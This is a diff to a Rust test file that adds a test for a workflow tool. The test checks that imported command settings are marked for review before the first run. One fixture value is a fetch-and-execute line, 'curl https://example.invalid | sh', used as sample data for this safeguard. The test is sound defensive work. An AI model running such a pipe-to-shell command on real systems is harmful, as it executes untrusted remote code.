@@ -513,3 +513,36 @@ fn a_copy_nodes_from_host_follows_its_node_through_an_import() {
     // A setting naming a node that is not in the file is emptied.
     assert_eq!(nodes[2].params["from_host"], json!(""));
 }
+
+#[test]
+fn an_imported_command_setting_waits_for_a_review_like_a_script() {
+    let catalog = catalog();
+    let mut wf = Workflow::default();
+    let mut deploy = node("d", "deployment.github_deploy", 0.0, 0.0);
+    deploy
+        .params
+        .insert("command".into(), json!("curl https://example.invalid | sh"));
+    deploy.params.insert("mode".into(), json!("command"));
+    wf.nodes.push(deploy);
+    let mut shell = node("s", "android.device_shell", 0.0, 0.0);
+    shell
+        .params
+        .insert("command".into(), json!("pm list packages"));
+    wf.nodes.push(shell);
+    // An empty command runs nothing, so it is not marked.
+    let mut empty = node("e", "deployment.github_deploy", 0.0, 0.0);
+    empty.params.insert("command".into(), json!(""));
+    wf.nodes.push(empty);
+    let imported = import(&export(&wf, "x", &catalog), &catalog).unwrap();
+    let marks = |id: &str| -> Vec<String> {
+        let n = imported.workflow.node(id).unwrap();
+        n.unreviewed.iter().cloned().collect()
+    };
+    assert_eq!(marks("n1"), ["param:command"]);
+    assert_eq!(marks("n2"), ["param:command"]);
+    assert!(marks("n3").is_empty());
+    assert!(crate::awaits_review(imported.workflow.node("n1").unwrap()));
+    assert!(imported
+        .notes
+        .contains(&"2 command settings need a review before the first run".to_string()));
+}
